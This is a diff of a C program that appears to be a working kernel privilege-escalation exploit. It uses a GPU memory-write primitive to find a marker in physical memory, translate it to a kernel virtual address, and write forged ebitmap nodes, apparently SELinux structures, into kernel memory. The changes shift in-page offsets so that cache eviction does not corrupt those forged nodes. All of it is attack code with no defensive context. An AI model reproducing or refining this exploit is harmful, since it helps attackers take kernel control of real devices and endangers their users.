@@ -2253,7 +2253,7 @@ int main(int argc, char **argv)
                     ^ ((uint64_t)(mtv.s & 0xffffff) << 8)
                     ^ ((uint64_t)(getpid() & 0xff) ^ (uint64_t)(a + 1));
                 struct pair mj[1];
-                mj[0].addr = drain_va + 19999ull * 0x1000ull + 0x800ull;
+                mj[0].addr = drain_va + 19999ull * 0x1000ull + 0xa00ull;
                 mj[0].val = marker;
                 if (chain_run(mj, 1, 10000) != 1) {
                     printf("[-] a%d: marker GPU write failed\n", a);
@@ -2276,8 +2276,8 @@ int main(int argc, char **argv)
                         int nh = window_scan(mneedle, 8, hits, 8);
                         for (int hi = 0; hi < nh && hi < 8; hi++) {
                             uint64_t cand = base + hits[hi];
-                            /* Must land at the exact +0x800 in-page offset we wrote. */
-                            if ((cand & 0xfffull) == 0x800ull && cand > 0x800ull) {
+                            /* Must land at the exact +0xa00 in-page offset we wrote. */
+                            if ((cand & 0xfffull) == 0xa00ull && cand > 0xa00ull) {
                                 marker_phys = cand;
                                 break;
                             }
@@ -2285,12 +2285,16 @@ int main(int argc, char **argv)
                     }
                 }
                 if (!marker_phys) {
-                    printf("[-] a%d: unique marker not found at +0x800, skip safely\n", a);
+                    printf("[-] a%d: unique marker not found at +0xa00, skip safely\n", a);
                     log_sync();
                     goto next;
                 }
-                uint64_t scratch_phys = marker_phys - 0x800ull;
-                uint64_t scratch_va = scratch_phys - ms + 0xffffffc000000000ull;
+                /* gpu_l2_evict() (called inside EVERY map_read/map_write) writes
+                 * 0x55 to offsets 0x000..0x0ff of all 20000 drain pages.  Put the
+                 * ebitmap at +0x800 (0x800..0x9ff) so cache-line eviction never
+                 * touches its nodes or next pointers.  Marker sits at +0xa00. */
+                uint64_t scratch_phys = marker_phys - 0xa00ull;
+                uint64_t scratch_va = scratch_phys - ms + 0xffffffc000000000ull + 0x800ull;
                 printf("[*] a%d: marker phys %llx -> scratch phys %llx va %llx\n",
                        a, (unsigned long long)marker_phys,
                        (unsigned long long)scratch_phys,
@@ -2310,7 +2314,7 @@ int main(int argc, char **argv)
                     uint32_t sb = (uint32_t)(i * 384);
                     memcpy(n + 0x38, &sb, 4);
                 }
-                if (map_write(scratch_phys, cbuf, sizeof cbuf) != 0) {
+                if (map_write(scratch_phys + 0x800ull, cbuf, sizeof cbuf) != 0) {
                     printf("[-] a%d: ebitmap scratch write failed\n", a);
                     goto next;
                 }
